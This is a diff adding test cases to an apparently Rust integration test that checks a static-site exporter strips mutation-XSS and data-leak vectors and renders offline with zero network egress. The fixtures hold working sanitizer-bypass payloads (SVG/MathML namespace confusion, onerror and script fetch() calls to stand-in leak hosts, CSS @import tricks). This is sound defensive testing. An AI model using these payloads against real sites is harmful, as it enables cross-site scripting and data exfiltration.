@@ -688,6 +688,8 @@ fn static_export_rewrites_sanitizes_hashes_and_renders_offline_with_zero_egress(
                <math><mtext><mglyph><title><img src=\"https://leak-f3b.example.invalid/i.png\" onerror=\"document.body.setAttribute('data-xss','f3b');fetch('https://leak-f3b.example.invalid/x')\"></title></mglyph></mtext></math>\
                <select><xmp><script>document.body.setAttribute('data-xss','f4');fetch('https://leak-f4.example.invalid/x')</script></xmp></select>\
                <math><mtext><table><mglyph><style><!--</style><img title=\"--&gt;&lt;img src='https://leak-foster.example.invalid/f.png' onerror=document.body.setAttribute('data-xss','foster')&gt;\"></style></mglyph></table></mtext></math>\
+               <svg><a href=\"https://leak-r6-svg-badge.example.invalid/t\">x</a><rect id=\"r6-svg-rect\" width=\"4\" height=\"4\"></rect><animateColor attributeName=\"fill\" to=\"url(https://leak-r6-ac.example.invalid/a.svg#g)\" dur=\"1s\"/></svg>\
+               <math><mi href=\"https://leak-r6-math-badge.example.invalid/t\">x</mi><style>body > p {{ color: green; }}</style></math>\
                <div><template shadowrootmode=\"open\"><script>document.body.setAttribute('data-xss','dsd');fetch('https://leak-dsd.example.invalid/x')</script><img src=\"https://leak-dsd.example.invalid/i.png\"><style>p {{ background: url(\"https://leak-dsd.example.invalid/c.png\"); }}</style><p>SafeDSD</p></template></div>\
                <form action=\"https://leak-form.example.invalid/submit\"></form>\
                <iframe srcdoc=\"<!doctype html><html><body><script>fetch('https://leak-srcdoc.example.invalid/inline')</script><script src='https://leak-srcdoc.example.invalid/s.js'></script><img src='https://leak-srcdoc.example.invalid/p.png'><a href='/about'>Inner</a></body></html>\"></iframe>\
@@ -697,6 +699,11 @@ fn static_export_rewrites_sanitizes_hashes_and_renders_offline_with_zero_egress(
         );
         let about_html = "<!doctype html><html><head><link rel=\"stylesheet\" href=\"/assets/app.css\"></head>\
                           <body><h1 id=\"team\">About Team</h1><a href=\"/\">Home</a></body></html>";
+        let quirks_html = "<html><body>\
+                           <svg><a href=\"https://leak-r6-q-svg-a.example.invalid/t\">x</a><link rel=\"stylesheet\" href=\"data:image/png,@import url('https://leak-r6-q-svg-link.example.invalid/a.css');\"></svg>\
+                           <math><mi href=\"https://leak-r6-q-math-mi.example.invalid/t\">x</mi><link rel=\"stylesheet\" href=\"data:image/png,@import url('https://leak-r6-q-math-link.example.invalid/b.css');\"></math>\
+                           <svg><iframe src=\"https://leak-r6-q-svg-iframe.example.invalid/t\"></iframe><link rel=\"stylesheet\" href=\"data:image/png,@import url('https://leak-r6-q-iframe-link.example.invalid/c.css');\"></svg>\
+                           <p>QuirksSafe</p></body></html>";
         let css = "@import url(\"https://leak-css.example.invalid/theme.css\");\n\
                    @\\69mport \"https://leak-css-escape.example.invalid/esc.css\";\n\
                    .hero { background-image: url(\"pixel.png\"); }\n\
@@ -719,6 +726,7 @@ fn static_export_rewrites_sanitizes_hashes_and_renders_offline_with_zero_egress(
             ("/".to_owned(), Route::html(index_html)),
             ("/old-about".to_owned(), Route::redirect_301("/about")),
             ("/about".to_owned(), Route::html(about_html)),
+            ("/quirks".to_owned(), Route::html(quirks_html)),
             (
                 "/search?v=1".to_owned(),
                 Route::html("<!doctype html><html><body><h1>Search V1</h1></body></html>"),
@@ -743,6 +751,7 @@ fn static_export_rewrites_sanitizes_hashes_and_renders_offline_with_zero_egress(
 
     let old_about_url = fixture.url("/old-about");
     let about_url = fixture.url("/about");
+    let quirks_url = fixture.url("/quirks");
     let search_v1_url = fixture.url("/search?v=1");
     let search_v2_url = fixture.url("/search?v=2");
     let unsafe_url = fixture.url("/CON/a:b?x=1");
@@ -753,6 +762,7 @@ fn static_export_rewrites_sanitizes_hashes_and_renders_offline_with_zero_egress(
     let seeds = vec![
         fixture.url("/"),
         old_about_url.clone(),
+        quirks_url.clone(),
         search_v1_url.clone(),
         search_v2_url.clone(),
         unsafe_url.clone(),
@@ -1157,8 +1167,30 @@ fn static_export_rewrites_sanitizes_hashes_and_renders_offline_with_zero_egress(
             && !index_html.contains("leak-dsd.example.invalid/c.png")
             && !index_html.contains("shadowrootmode")
             && !index_html.contains("src=\"https://leak-f3b.example.invalid/i.png\"")
-            && !index_html.contains("leak-foster.example.invalid"),
-        "R5 HTML5/MathML/DSD vector survived in index.html: {index_html}"
+            && !index_html.contains("leak-foster.example.invalid")
+            && !index_html.to_ascii_lowercase().contains("animatecolor")
+            && !index_html.contains("leak-r6-ac.example.invalid"),
+        "R5/R6 HTML5/MathML/DSD vector survived in index.html: {index_html}"
+    );
+    assert!(
+        index_html.contains(r#"</a><rect id="r6-svg-rect" width="4" height="4"></rect></svg>"#),
+        "R6 missing <svg><a> must not inject <span> or truncate sibling <rect>: {index_html}"
+    );
+    assert!(
+        index_html.contains("</mi><style>body &gt; p { color: green; }</style></math>"),
+        "R6 missing <math><mi> must not inject <span> or eject <style>: {index_html}"
+    );
+
+    let quirks_local = find_file(&quirks_url)["local_path"].as_str().unwrap();
+    let rewritten_quirks = std::fs::read_to_string(out_dir.join(quirks_local)).unwrap();
+    assert!(
+        !rewritten_quirks.contains("goodfetch-missing-badge")
+            && !rewritten_quirks.contains("<span")
+            && !rewritten_quirks.contains("data:image/png,@import")
+            && !rewritten_quirks.contains("leak-r6-q-svg-link.example.invalid")
+            && !rewritten_quirks.contains("leak-r6-q-math-link.example.invalid")
+            && !rewritten_quirks.contains("leak-r6-q-iframe-link.example.invalid"),
+        "R6 quirks-mode foreign badge/link vector survived: {rewritten_quirks}"
     );
 
     let svg_entry = find_file(&svg_url);
@@ -1233,6 +1265,49 @@ fn static_export_rewrites_sanitizes_hashes_and_renders_offline_with_zero_egress(
         !dom.contains("<script"),
         "no script tags may remain in dumped DOM: {dom}"
     );
+    assert!(
+        dom.contains(r#"</a><rect id="r6-svg-rect" width="4" height="4"></rect></svg>"#),
+        "Chromium DOM must keep <rect> inside <svg> after missing <svg><a>: {dom}"
+    );
+    assert!(
+        dom.contains("</mi><style>body > p { color: green; }</style></math>")
+            || dom.contains("</mi><style>body &gt; p { color: green; }</style></math>"),
+        "Chromium DOM must keep <style> inside <math> without <span> breakout: {dom}"
+    );
+
+    // Also open the quirks-mode foreign-badge + `<link rel="stylesheet" href="data:...">`
+    // page in real Chromium behind the same counting proxy and a separate NetLog.
+    let quirks_net_log_path = env.folder().join("static-export-quirks-netlog.json");
+    let quirks_file_url = url::Url::from_file_path(out_dir.join(quirks_local))
+        .unwrap()
+        .to_string();
+    let mut quirks_switches = goodfetch_engine::pinned_download::chromium_background_traffic_off();
+    quirks_switches.push(format!("--proxy-server={}", proxy.proxy_url()));
+    quirks_switches.push(format!("--log-net-log={}", quirks_net_log_path.display()));
+    quirks_switches.push("--virtual-time-budget=3000".to_owned());
+    let quirks_switch_refs: Vec<&str> = quirks_switches.iter().map(String::as_str).collect();
+
+    let quirks_browser = chrome_for_testing_dumping_dom(
+        &env,
+        &cache,
+        ("static.test", IpAddr::V4(Ipv4Addr::LOCALHOST)),
+        &quirks_switch_refs,
+        &quirks_file_url,
+    )
+    .expect("Chrome for Testing launches for quirks-mode static export");
+
+    let mut quirks_dom = String::new();
+    let mut quirks_stdout = quirks_browser.child().stdout.take().unwrap();
+    quirks_stdout.read_to_string(&mut quirks_dom).unwrap();
+    let quirks_status = quirks_browser.close_stdin_and_wait().unwrap();
+    assert!(
+        quirks_status.success(),
+        "Chrome for Testing quirks check exited with {quirks_status}"
+    );
+    assert!(
+        quirks_dom.contains("QuirksSafe") && !quirks_dom.contains("goodfetch-missing-badge"),
+        "quirks-mode Chromium DOM unexpected: {quirks_dom}"
+    );
 
     // Only Chromium's two hard-wired internal sinkhole endpoints (`gaia.invalid`
     // and `components.invalid`, ADR 0043) may touch the loopback proxy; zero
@@ -1255,8 +1330,22 @@ fn static_export_rewrites_sanitizes_hashes_and_renders_offline_with_zero_egress(
         "opening exported static HTML triggered unexpected proxy requests: {unexpected_proxy_requests:#?}"
     );
 
-    let net_log = NetLog::read(&net_log_path).expect("NetLog parses cleanly");
     let ipv6_route_probe: SocketAddr = "[2001:4860:4860::8888]:443".parse().unwrap();
+    let quirks_net_log = NetLog::read(&quirks_net_log_path).expect("quirks NetLog parses cleanly");
+    let quirks_non_loopback: Vec<_> = quirks_net_log
+        .sockets()
+        .iter()
+        .filter(|socket| {
+            !(socket.address.ip().is_loopback()
+                || (socket.transport == SocketTransport::Udp && socket.address == ipv6_route_probe))
+        })
+        .collect();
+    assert!(
+        quirks_non_loopback.is_empty(),
+        "Chromium opened non-loopback sockets on quirks-mode static HTML: {quirks_non_loopback:?}"
+    );
+
+    let net_log = NetLog::read(&net_log_path).expect("NetLog parses cleanly");
     let non_loopback: Vec<_> = net_log
         .sockets()
         .iter()
